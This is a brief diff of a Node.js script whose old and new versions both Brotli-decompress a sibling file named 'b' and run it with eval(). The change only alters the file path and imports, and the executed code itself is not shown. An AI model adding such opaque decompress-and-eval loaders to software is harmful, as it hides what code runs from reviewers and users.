@@ -1,2 +1,3 @@
-import f from"fs";import{brotliDecompressSync as d}from"zlib"
-eval(d(f.readFileSync(process.argv[1].slice(0,-7)+'b'))+'')
+import f from'fs'
+import z from'zlib'
+eval(''+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/b')))
